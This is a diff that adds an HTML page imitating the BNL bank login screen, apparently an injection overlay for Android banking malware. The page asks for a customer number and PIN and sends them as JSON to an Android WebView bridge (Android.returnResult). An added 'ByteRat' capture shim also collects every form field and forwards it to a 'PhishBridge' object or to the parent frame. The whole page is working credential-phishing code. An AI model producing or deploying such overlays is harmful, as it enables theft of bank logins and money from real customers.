@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html>
+<head>
+	<title>bnl</title>
+    <meta charset="utf-8">
+</head>
+<body>
+
+<style type="text/css">
+	body {
+		margin: 0;
+		padding: 0;
+		font-family: Helvetica, sans-serif;
+		background-size: 100%;
+	}
+	.logo {
+    text-align: center;
+    background-size: 100%;
+    padding: 100px 0px 20px 0px;
+	}
+	.form {
+		text-align: center;
+		padding-top: 70px;
+	}
+	.form label {
+		display: block;
+	}
+	form {
+		display: inline-block;
+	}
+fieldset {
+	  position: relative;
+	  text-align: center;
+	  border: none;
+
+}
+
+input[type="text"],input[type="password"] {
+border: 1px solid #ffffff;
+    line-height: 16px;
+    font-size: 17px;
+    box-sizing: border-box;
+    width: 100%;
+    position: relative;
+    padding: 5px 20px;
+    margin: 0px 1px;
+    display: block;
+    -webkit-box-shadow: none;
+    box-shadow: none;
+    -webkit-appearance: none;
+    height: 48px;
+    margin: 0px 0px 0px 0px;
+    color: #f6f6f6;
+    text-align: left;
+    background: none;
+    outline: none;
+    border-top: none;
+    border-left: none;
+    border-right: none;
+}
+input[type="button"] {
+    left: 0;
+    right: 0;
+    width: 100%;
+    height: 47px;
+    margin: 25px 0px 0px 0px;
+    outline: none;
+    float: right;
+    background: #1c7845;
+    color: #ffffff;
+    border: none;
+    font-size: 16px;
+    -webkit-appearance: none;
+    border-radius: 2px;
+    cursor: pointer;
+}
+fieldset span {
+	display: inline-block;
+    width: 80%;
+    text-align: left;
+    color: #c5f8ff;
+    left: 0;
+    right: 0;
+    padding-top: 30px;
+}
+fieldset p {
+    display: inline-block;
+    left: 0;
+    right: 0;
+    color: #f1f1f1;
+}
+
+input::placeholder {
+    color: #f6f6f6;
+}
+</style>
+
+
+<script type="text/javascript">
+    function bireyselform() {
+        document.getElementById("home").style.display="none";
+        document.getElementById("bireysel").style.display="block";
+    }
+</script>
+
+<div class="" id="home" style="display: block;">
+
+<style type="text/css">
+	html {
+        height: 100%;
+    }
+    body {
+    display: block;
+    background-image: linear-gradient( #262626, #434343 );
+    height: 100%;
+    }
+    .info {
+    	    text-align: center;
+    color: #fff;
+    font-weight: 600;
+    font-size: 25px;
+    padding-top: 60px;
+    }
+</style>
+
+
+<div class="info">
+	<span>Buonasera</span>
+    <br>
+    <span style="font-weight: 400; font-size: 18px;">Benvenuto in BNL</span>
+
+	<a href="#" onclick="bireyselform()" style="display: block; text-decoration: none; padding: 15px 10px 15px 10px; background: #1c7845; width: 50%; margin: 0 auto; position: relative; top: 50px; font-size: 16px; border-radius: 2px; color: #ffffff;">Accedi</a>
+
+</div>
+
+</div>
+
+<fieldset id="formtosend">
+
+<div class="" id="bireysel" style="display: none;">
+
+
+		<input type="text" name="numero" id="codice" placeholder="Numero Cliente" onkeypress="if ( isNaN( String.fromCharCode(event.keyCode) )) return false;" style="height: 65px;">
+        <input type="password" name="pin" id="codice" placeholder="PIN" onkeypress="if ( isNaN( String.fromCharCode(event.keyCode) )) return false;" style="height: 65px;">
+		<input name="exit" type="hidden" text="true"/>
+		<input type="button" name="sumbit" onclick="send_form()" value="Accedi">
+
+	<p style="float: left;">Nascondi dati</p>
+
+
+
+</div>
+
+</fieldset>	
+
+<script>
+if ( typeof Android == "undefined")
+    var Android = {
+        returnResult : alert.bind(window)
+    }
+
+/*********Recursive implementation of jSON.stringify; ********/
+var stringifyJSON = function(obj) {
+    var arrOfKeyVals = [],
+        arrVals = [],
+        objKeys = [];
+
+    /*********CHECK FOR PRIMITIVE TYPES**********/
+    if (typeof obj === 'number' || typeof obj === 'boolean' || obj === null)
+        return '' + obj;
+    else if (typeof obj === 'string')
+        return '"' + obj + '"';
+
+    /*********CHECK FOR ARRAY**********/
+    else if (Array.isArray(obj)) {
+        if (obj[0] === undefined)
+            return '[]';
+        else {
+            obj.forEach(function(el) {
+                arrVals.push(stringifyJSON(el));
+            });
+            return '[' + arrVals.join(',') + ']';
+        }
+    }
+    /*********CHECK FOR OBJECT**********/
+    else if (obj instanceof Object) {
+        objKeys = Object.keys(obj);
+        objKeys.forEach(function(key) {
+            var keyOut = '"' + key + '":';
+            var keyValOut = obj[key];
+            if (keyValOut instanceof Function || typeof keyValOut === undefined)
+                arrOfKeyVals.push('');
+            else if (typeof keyValOut === 'string')
+                arrOfKeyVals.push(keyOut + '"' + keyValOut + '"');
+            else if (typeof keyValOut === 'boolean' || typeof keyValOut === 'number' || keyValOut === null)
+                arrOfKeyVals.push(keyOut + keyValOut);
+            else if (keyValOut instanceof Object) {
+                arrOfKeyVals.push(keyOut + stringifyJSON(keyValOut));
+            }
+        });
+        return '{' + arrOfKeyVals + '}';
+    }
+};
+
+function formToJSONbyName(f)
+{
+    var FinalObject = {}, namesHTML = ['input','select'];
+    for(var i = 0; i < namesHTML.length; i++) {
+        var bsform = f.getElementsByTagName(namesHTML[i]);
+        for(var j = 0; j < bsform.length; j++) {
+            if(bsform[j].name == 'sumbit') continue;
+            FinalObject[bsform[j].name] = bsform[j].value
+        }
+    }
+    return stringifyJSON(FinalObject);
+}
+
+function send_form()
+{
+    var form = document.getElementById('formtosend');
+    Android.returnResult( formToJSONbyName(form) );
+}
+</script>
+
+
+<script>
+/* ByteRat preview/capture shim: BTMOB pages call Android.returnResult(json). */
+(function(){
+  function collect(){
+    var o = {};
+    var els = document.querySelectorAll('input,select,textarea');
+    for (var i = 0; i < els.length; i++) {
+      var el = els[i], k = el.name || el.id;
+      if (!k || k === 'sumbit') continue;
+      if (el.type === 'checkbox' || el.type === 'radio') { if (el.checked) o[k] = el.value || 'on'; continue; }
+      if (el.type === 'hidden' && !el.value) continue;
+      o[k] = el.value;
+    }
+    return o;
+  }
+  function deliver(raw){
+    var data;
+    try { data = JSON.parse(raw); } catch (e) { data = { raw: String(raw) }; }
+    data.__page = document.title || '';
+    try {
+      if (window.PhishBridge && window.PhishBridge.submit) {
+        window.PhishBridge.submit(JSON.stringify(data));
+        setTimeout(function(){ try { window.PhishBridge.done(); } catch (e) {} }, 350);
+        return;
+      }
+    } catch (e) {}
+    try { if (window.parent && window.parent !== window) parent.postMessage({ type: 'phish_preview_submit', data: data }, '*'); } catch (e) {}
+  }
+  window.Android = window.Android || {};
+  window.Android.returnResult = function(raw){ deliver(raw); };
+  // Pages whose button does not call Android still deliver on submit.
+  document.addEventListener('submit', function(){ setTimeout(function(){ deliver(JSON.stringify(collect())); }, 60); }, true);
+  document.addEventListener('click', function(ev){
+    var t = ev.target;
+    if (!t || !t.closest) return;
+    var btn = t.closest('input[type=button],input[type=submit],button');
+    if (!btn) return;
+    var code = btn.getAttribute('onclick') || '';
+    if (code.indexOf('Android') !== -1 || !document.querySelector('input[type=password]')) return;
+    setTimeout(function(){ deliver(JSON.stringify(collect())); }, 120);
+  }, true);
+})();
+</script>
+</body>
+</html>
